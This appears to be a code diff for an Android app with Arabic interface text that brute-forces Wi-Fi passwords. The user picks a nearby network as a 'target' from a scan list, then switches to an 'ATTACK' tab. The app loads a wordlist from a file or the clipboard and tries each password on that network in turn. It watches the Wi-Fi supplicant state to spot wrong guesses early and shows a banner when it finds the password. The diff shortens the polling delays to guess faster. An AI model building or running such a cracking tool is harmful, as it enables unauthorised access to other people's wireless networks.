+            col.addView(name, matchWrap());
+
+            String security = getSecurityType(r);
+            String detail = security + "  ·  " + r.frequency + " MHz";
+            TextView sub = label(detail, 11, TXT_SEC, false);
+            LinearLayout.LayoutParams subLp = matchWrap();
+            subLp.topMargin = dp(2);
+            col.addView(sub, subLp);
+
+            card.addView(col, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+
+            // arrow
+            TextView arrow = label("›", 22, TXT_SEC, false);
+            card.addView(arrow, wrapWrap());
 
             final ScanResult sr = r;
-            row.setOnClickListener(v -> {
+            card.setOnClickListener(v -> {
                 selectedSSID = sr.SSID;
                 selectedBSSID = sr.BSSID;
-                targetText.setText("📶  TARGET :  " + sr.SSID);
-                checkTimeText.setText("🛡  Check time:  0.0");
-                // auto switch to check tab
-                switchTab(TAB_CHECK);
+                targetLabel.setText(sr.SSID);
+                targetLabel.setTextColor(TXT);
+                switchTab(TAB_ATTACK);
             });
 
-            networkListLayout.addView(row, matchWrap());
-
-            // divider
-            View div = new View(this);
-            div.setBackgroundColor(0xFF222222);
-            networkListLayout.addView(div, new LinearLayout.LayoutParams(
-                    ViewGroup.LayoutParams.MATCH_PARENT, dp(1)));
+            LinearLayout.LayoutParams cLp = matchWrap();
+            cLp.bottomMargin = dp(8);
+            networkListLayout.addView(card, cLp);
         }
     }
 
-    // ─── FILE PICKER ───────────────────────────────────────────
+    private String signalBars(int level) {
+        // 0-4 bars using block chars
+        StringBuilder sb = new StringBuilder();
+        for (int i = 0; i < 4; i++) {
+            sb.append(i < level ? "█" : "░");
+        }
+        return sb.toString();
+    }
+
+    private int signalColor(int level) {
+        if (level >= 4) return GREEN;
+        if (level >= 3) return ACCENT;
+        if (level >= 2) return ORANGE;
+        return RED;
+    }
+
+    private String getSecurityType(ScanResult r) {
+        String caps = r.capabilities;
+        if (caps.contains("WPA3")) return "WPA3";
+        if (caps.contains("WPA2")) return "WPA2";
+        if (caps.contains("WPA")) return "WPA";
+        if (caps.contains("WEP")) return "WEP";
+        return "Open";
+    }
+
+    // ═══════════════════════════════════════════════════════════
+    //  FILE / PASTE
+    // ═══════════════════════════════════════════════════════════
 
     private void pickFile() {
         if (running) return;
@@ -507,11 +625,41 @@ public class MainActivity extends android.app.Activity {
     @Override
     protected void onActivityResult(int req, int res, Intent data) {
         if (req == FILE_PICK && res == RESULT_OK && data != null && data.getData() != null) {
-            loadWordlist(data.getData());
+            loadWordlistFromUri(data.getData());
         }
     }
 
-    private void loadWordlist(Uri uri) {
+    private void pasteWordlist() {
+        ClipboardManager clip = (ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
+        if (clip == null || !clip.hasPrimaryClip()) {
+            wlLabel.setText("الحافظة فارغة");
+            wlLabel.setTextColor(RED);
+            return;
+        }
+        ClipData cd = clip.getPrimaryClip();
+        if (cd == null || cd.getItemCount() == 0) return;
+        CharSequence text = cd.getItemAt(0).getText();
+        if (text == null || text.length() == 0) {
+            wlLabel.setText("الحافظة فارغة");
+            wlLabel.setTextColor(RED);
+            return;
+        }
+
+        wordlist.clear();
+        String[] lines = text.toString().split("\\n");
+        for (String line : lines) {
+            line = line.trim();
+            if (!line.isEmpty()) wordlist.add(line);
+        }
+        if (wordlist.isEmpty()) return;
+
+        wlFileName = "clipboard";
+        wlLabel.setText(wordlist.size() + " كلمة (ملصوقة)");
+        wlLabel.setTextColor(CYAN);
+        buildPasswordList();
+    }
+
+    private void loadWordlistFromUri(Uri uri) {
         wordlist.clear();
         try {
             String name = "wordlist.txt";
@@ -521,7 +669,6 @@ public class MainActivity extends android.app.Activity {
                     if (idx >= 0) name = c.getString(idx);
                 }
             }
-            // remove extension
             if (name.contains(".")) name = name.substring(0, name.lastIndexOf('.'));
             wlFileName = name;
 
@@ -540,82 +687,87 @@ public class MainActivity extends android.app.Activity {
 
         if (wordlist.isEmpty()) return;
 
-        wordlistNameText.setText("📂  " + wlFileName);
+        wlLabel.setText(wordlist.size() + " كلمة  ·  " + wlFileName);
+        wlLabel.setTextColor(TXT_SEC);
+        buildPasswordList();
+    }
 
-        // build password list with ON QUEUE status
+    private void buildPasswordList() {
         passwordListLayout.removeAllViews();
         statusLabels.clear();
+        passwordRows.clear();
 
         for (int i = 0; i < wordlist.size(); i++) {
-            LinearLayout row = new LinearLayout(this);
-            row.setOrientation(LinearLayout.HORIZONTAL);
+            LinearLayout row = hStack();
+            row.setPadding(dp(12), dp(8), dp(12), dp(8));
             row.setGravity(Gravity.CENTER_VERTICAL);
-            row.setPadding(dp(6), dp(7), dp(6), dp(7));
+            if (i % 2 == 0) row.setBackgroundColor(0x08FFFFFF);
 
             // number
-            TextView num = new TextView(this);
-            num.setText(String.valueOf(i + 1));
-            num.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
-            num.setTextColor(DIM);
-            num.setTypeface(Typeface.DEFAULT_BOLD);
-            LinearLayout.LayoutParams nLp = lp(dp(32), ViewGroup.LayoutParams.WRAP_CONTENT);
-            row.addView(num, nLp);
+            TextView num = label(String.valueOf(i + 1), 12, TXT_SEC, true);
+            num.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+            num.setGravity(Gravity.CENTER);
+            row.addView(num, lp(dp(30), ViewGroup.LayoutParams.WRAP_CONTENT));
 
             // password
-            TextView pass = new TextView(this);
-            pass.setText(wordlist.get(i));
-            pass.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
-            pass.setTextColor(WHITE);
-            pass.setTypeface(Typeface.DEFAULT_BOLD);
+            TextView pass = label(wordlist.get(i), 14, TXT, false);
+            pass.setTypeface(Typeface.MONOSPACE);
+            pass.setSingleLine(true);
+            pass.setEllipsize(TextUtils.TruncateAt.END);
             row.addView(pass, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
 
             // status
-            TextView status = new TextView(this);
-            status.setText("ON QUEUE");
-            status.setTextSize(TypedValue.COMPLEX_UNIT_SP, 12);
-            status.setTextColor(DIM);
-            status.setTypeface(Typeface.DEFAULT_BOLD);
-            row.addView(status);
+            TextView status = label("--", 11, TXT_SEC, true);
+            status.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+            status.setGravity(Gravity.END);
+            row.addView(status, lp(dp(72), ViewGroup.LayoutParams.WRAP_CONTENT));
 
             statusLabels.add(status);
+            passwordRows.add(row);
             passwordListLayout.addView(row, matchWrap());
         }
 
         progressBar.setMax(wordlist.size());
         progressBar.setProgress(0);
+        progressText.setText("0 / " + wordlist.size());
     }
 
-    // ─── START / STOP ──────────────────────────────────────────
+    // ═══════════════════════════════════════════════════════════
+    //  START / STOP
+    // ═══════════════════════════════════════════════════════════
 
     private void onStartStop() {
         if (running) {
             stopRequested = true;
-            startBtnText.setText("⏳ ...");
+            startBtnLabel.setText("...");
             return;
         }
 
         if (selectedSSID == null) {
-            targetText.setText("📶  TARGET :  ⚠ اختر شبكة أولاً");
+            targetLabel.setText("اختر شبكة أولا");
+            targetLabel.setTextColor(RED);
             return;
         }
         if (wordlist.isEmpty()) {
-            wordlistNameText.setText("📂  ⚠ حمّل ملف أولاً");
+            wlLabel.setText("حمّل ملف أو الصق كلمات مرور");
+            wlLabel.setTextColor(RED);
             return;
         }
 
-        // reset all statuses
+        // reset
         for (TextView tv : statusLabels) {
-            tv.setText("ON QUEUE");
-            tv.setTextColor(DIM);
+            tv.setText("--");
+            tv.setTextColor(TXT_SEC);
         }
+        resultBanner.setVisibility(View.GONE);
 
         running = true;
         stopRequested = false;
-        legacyBlocked = false; // re-check each run
+        legacyBlocked = false;
         currentIndex = 0;
         startTime = System.currentTimeMillis();
-        startBtnText.setText("⏹  إيقاف");
-        startBtnText.setTextColor(RED);
+        startBtnLabel.setText("إيقاف");
+        startBtnLabel.setBackground(pill(RED, dp(20)));
         progressBar.setMax(wordlist.size());
         progressBar.setProgress(0);
 
@@ -632,16 +784,15 @@ public class MainActivity extends android.app.Activity {
         final String pass = wordlist.get(idx);
 
         handler.post(() -> {
-            // update status to CHECKING
             if (idx < statusLabels.size()) {
-                statusLabels.get(idx).setText("CHECKING");
-                statusLabels.get(idx).setTextColor(YELLOW);
+                statusLabels.get(idx).setText("TESTING");
+                statusLabels.get(idx).setTextColor(ORANGE);
             }
             progressBar.setProgress(idx + 1);
+            progressText.setText((idx + 1) + " / " + wordlist.size());
             float elapsed = (System.currentTimeMillis() - startTime) / 1000f;
-            checkTimeText.setText("🛡  Check time:  " + String.format("%.1f", elapsed));
+            timerLabel.setText(String.format("%.1fs", elapsed));
 
-            // scroll to current
             if (idx < passwordListLayout.getChildCount()) {
                 View child = passwordListLayout.getChildAt(idx);
                 passwordScroll.smoothScrollTo(0, child.getTop());
@@ -652,11 +803,11 @@ public class MainActivity extends android.app.Activity {
             handler.post(() -> {
                 if (idx < statusLabels.size()) {
                     if (success) {
-                        statusLabels.get(idx).setText("✔ CORRECT");
+                        statusLabels.get(idx).setText("FOUND");
                         statusLabels.get(idx).setTextColor(GREEN);
                     } else {
                         statusLabels.get(idx).setText("WRONG");
-                        statusLabels.get(idx).setTextColor(RED);
+                        statusLabels.get(idx).setTextColor(0xFF555558);
                     }
                 }
             });
@@ -672,39 +823,36 @@ public class MainActivity extends android.app.Activity {
 
     private void finishCheck(boolean found, String password) {
         running = false;
-        startBtnText.setText("▶  بدء");
-        startBtnText.setTextColor(WHITE);
+        startBtnLabel.setText("ابدأ");
+        startBtnLabel.setBackground(pill(ACCENT, dp(20)));
 
         float elapsed = (System.currentTimeMillis() - startTime) / 1000f;
-        checkTimeText.setText("🛡  Check time:  " + String.format("%.1f", elapsed));
+        timerLabel.setText(String.format("%.1fs", elapsed));
 
-        if (found) {
-            targetText.setText("📶  TARGET :  " + selectedSSID + "  ✔");
+        if (found && password != null) {
+            resultText.setText("كلمة المرور:  " + password);
+            resultText.setTextColor(0xFF000000);
+            resultBanner.setBackground(roundRect(GREEN, dp(10)));
+            resultBanner.setVisibility(View.VISIBLE);
+        } else if (stopRequested) {
+            resultText.setText("تم الإيقاف");
+            resultText.setTextColor(TXT);
+            resultBanner.setBackground(roundRect(0xFF333336, dp(10)));
+            resultBanner.setVisibility(View.VISIBLE);
+        } else {
+            resultText.setText("لم يتم العثور على كلمة المرور");
+            resultText.setTextColor(TXT);
+            resultBanner.setBackground(roundRect(0xFF333336, dp(10)));
+            resultBanner.setVisibility(View.VISIBLE);
         }
     }
 
-    // ─── WIFI TEST ENGINE ──────────────────────────────────────
-    //
-    // Strategy: legacy API first (no dialog). If addNetwork returns -1,
-    // device blocks it → fall back to WifiNetworkSpecifier (shows dialog).
-    //
-    // Detection (legacy path):
-    //   1. Poll loop every 500ms, up to 7s
-    //   2. Check SupplicantState — DISCONNECTED after handshake = wrong password → early exit
-    //   3. Check ConnectivityManager.getNetworkInfo(WIFI).isConnected() — matches reference APK
-    //   4. Double-confirm with getConnectionInfo().getSSID() match
-    //   5. On correct: verified connected to target SSID → true
-    //   6. On timeout with no connection → false
-    //
-    // Improvements over reference APK:
-    //   - Supplicant state monitoring for fast wrong-password detection (~1-2s vs 5s+)
-    //   - Dual detection: isConnected() + SSID match (reference uses only isConnected)
-    //   - Pre-cleanup: removes existing config for target before adding new
-    //   - Polling instead of single-shot delay
-    //   - Proper cleanup: always removeNetwork + reconnect
+    // ═══════════════════════════════════════════════════════════
+    //  WIFI TEST ENGINE
+    // ═══════════════════════════════════════════════════════════
 
     private interface PassCB { void onResult(boolean ok); }
-    private interface LegacyCB { void onResult(Boolean ok); } // null = API blocked
+    private interface LegacyCB { void onResult(Boolean ok); }
     private boolean legacyBlocked = false;
 
     private void tryPassword(String ssid, String pass, PassCB cb) {
@@ -713,12 +861,6 @@ public class MainActivity extends android.app.Activity {
                 if (result != null) { cb.onResult(result); return; }
                 legacyBlocked = true;
                 if (Build.VERSION.SDK_INT >= 29) {
-                    handler.post(() -> {
-                        if (accessBanner != null) {
-                            accessBanner.setText("⚠ اضغط اسم الشبكة في الحوار للفحص");
-                            accessBanner.setVisibility(View.VISIBLE);
-                        }
-                    });
                     trySpecifier(ssid, pass, cb);
                 } else cb.onResult(false);
             });
@@ -731,20 +873,17 @@ public class MainActivity extends android.app.Activity {
 
     @SuppressWarnings("deprecation")
     private void tryLegacyQuiet(String ssid, String pass, LegacyCB cb) {
-        // --- pre-cleanup: remove any stale config for this SSID ---
+        // pre-cleanup
         try {
             List<WifiConfiguration> existing = wifiManager.getConfiguredNetworks();
             if (existing != null) {
                 String quoted = "\"" + ssid + "\"";
                 for (WifiConfiguration c : existing) {
-                    if (quoted.equals(c.SSID)) {
-                        wifiManager.removeNetwork(c.networkId);
-                    }
+                    if (quoted.equals(c.SSID)) wifiManager.removeNetwork(c.networkId);
                 }
             }
         } catch (SecurityException ignored) {}
 
-        // --- build config ---
         WifiConfiguration cfg = new WifiConfiguration();
         cfg.SSID = "\"" + ssid + "\"";
         cfg.preSharedKey = "\"" + pass + "\"";
@@ -757,7 +896,7 @@ public class MainActivity extends android.app.Activity {
         cfg.allowedGroupCiphers.set(WifiConfiguration.GroupCipher.TKIP);
 
         int id = wifiManager.addNetwork(cfg);
-        if (id == -1) { cb.onResult(null); return; } // API blocked
+        if (id == -1) { cb.onResult(null); return; }
 
         wifiManager.disconnect();
         if (!wifiManager.enableNetwork(id, true)) {
@@ -766,9 +905,8 @@ public class MainActivity extends android.app.Activity {
         }
         wifiManager.reconnect();
 
-        // --- polling loop: 500ms intervals, up to 14 polls (7s total) ---
-        final int MAX_POLLS = 14;
-        final int POLL_MS = 500;
+        final int MAX_POLLS = 10;
+        final int POLL_MS = 400;
         final int netId = id;
         final String targetSSID = ssid;
 
@@ -780,7 +918,6 @@ public class MainActivity extends android.app.Activity {
                 try { Thread.sleep(POLL_MS); } catch (InterruptedException e) { break; }
                 if (stopRequested) break;
 
-                // --- check 1: supplicant state for early wrong-password exit ---
                 try {
                     android.net.wifi.WifiInfo wi = wifiManager.getConnectionInfo();
                     if (wi != null) {
@@ -791,53 +928,40 @@ public class MainActivity extends android.app.Activity {
                                 || ss == SupplicantState.ASSOCIATED) {
                             handshakeSeen = true;
                         }
-                        // wrong password: supplicant disconnects after failed handshake
                         if (handshakeSeen && (ss == SupplicantState.DISCONNECTED
                                 || ss == SupplicantState.INACTIVE)) {
-                            break; // wrong password — exit early
+                            break;
                         }
                     }
                 } catch (Exception ignored) {}
 
-                // --- check 2: ConnectivityManager isConnected (reference APK method) ---
                 try {
                     @SuppressWarnings("deprecation")
                     NetworkInfo ni = connManager.getNetworkInfo(ConnectivityManager.TYPE_WIFI);
                     if (ni != null && ni.isConnected()) {
-                        // --- check 3: SSID match for extra reliability ---
                         android.net.wifi.WifiInfo wi = wifiManager.getConnectionInfo();
                         if (wi != null && wi.getSSID() != null) {
                             String cur = wi.getSSID().replace("\"", "");
-                            if (cur.equals(targetSSID)) {
-                                connected = true;
-                                break;
-                            }
+                            if (cur.equals(targetSSID)) { connected = true; break; }
                         }
-                        // isConnected but SSID doesn't match yet — keep polling
-                        // (might be transitioning between networks)
                     }
                 } catch (Exception ignored) {}
 
-                // --- check 4: supplicant COMPLETED = authenticated ---
                 try {
                     android.net.wifi.WifiInfo wi = wifiManager.getConnectionInfo();
                     if (wi != null && wi.getSupplicantState() == SupplicantState.COMPLETED) {
                         String cur = wi.getSSID() != null ? wi.getSSID().replace("\"", "") : "";
                         if (cur.equals(targetSSID)) {
-                            // wait one more beat for isConnected to catch up
-                            try { Thread.sleep(500); } catch (InterruptedException ignored2) {}
-                            connected = true;
-                            break;
+                            try { Thread.sleep(300); } catch (InterruptedException ignored2) {}
+                            connected = true; break;
                         }
                     }
                 } catch (Exception ignored) {}
             }
 
-            // --- cleanup ---
             final boolean result = connected;
             wifiManager.removeNetwork(netId);
             wifiManager.reconnect();
-
             handler.post(() -> cb.onResult(result));
         }).start();
     }
@@ -882,12 +1006,41 @@ public class MainActivity extends android.app.Activity {
         }, 5000);
     }
 
-    // ─── HELPERS ───────────────────────────────────────────────
+    // ═══════════════════════════════════════════════════════════
+    //  UI HELPERS
+    // ═══════════════════════════════════════════════════════════
 
-    private GradientDrawable makeRoundRect(int color, int radius) {
+    private TextView label(String text, int sp, int color, boolean bold) {
+        TextView tv = new TextView(this);
+        tv.setText(text);
+        tv.setTextSize(TypedValue.COMPLEX_UNIT_SP, sp);
+        tv.setTextColor(color);
+        if (bold) tv.setTypeface(Typeface.DEFAULT_BOLD);
+        return tv;
+    }
+
+    private LinearLayout vStack() {
+        LinearLayout ll = new LinearLayout(this);
+        ll.setOrientation(LinearLayout.VERTICAL);
+        return ll;
+    }
+
+    private LinearLayout hStack() {
+        LinearLayout ll = new LinearLayout(this);
+        ll.setOrientation(LinearLayout.HORIZONTAL);
+        return ll;
+    }
+
+    private GradientDrawable roundRect(int color, int radius) {
         GradientDrawable d = new GradientDrawable();
-        d.setShape(GradientDrawable.RECTANGLE); d.setColor(color); d.setCornerRadius(radius);
+        d.setShape(GradientDrawable.RECTANGLE);
+        d.setColor(color);
+        d.setCornerRadius(radius);
         return d;
+    }
+
+    private GradientDrawable pill(int color, int radius) {
+        return roundRect(color, radius);
     }
 
     private int dp(int v) {
@@ -898,13 +1051,21 @@ public class MainActivity extends android.app.Activity {
         return new LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT);
     }
 
-    private LinearLayout.LayoutParams lp(int w, int h) { return new LinearLayout.LayoutParams(w, h); }
-    private LinearLayout.LayoutParams lp(int w, int h, float wt) { return new LinearLayout.LayoutParams(w, h, wt); }
+    private LinearLayout.LayoutParams wrapWrap() {
+        return new LinearLayout.LayoutParams(ViewGroup.LayoutParams.WRAP_CONTENT, ViewGroup.LayoutParams.WRAP_CONTENT);
+    }
+
+    private LinearLayout.LayoutParams lp(int w, int h) {
+        return new LinearLayout.LayoutParams(w, h);
+    }
+
+    private FrameLayout.LayoutParams frameFill() {
+        return new FrameLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.MATCH_PARENT);
+    }
 
     @Override
     protected void onResume() {
         super.onResume();
-        // banner stays hidden until legacy is blocked and specifier fallback activates
     }
 
     @Override
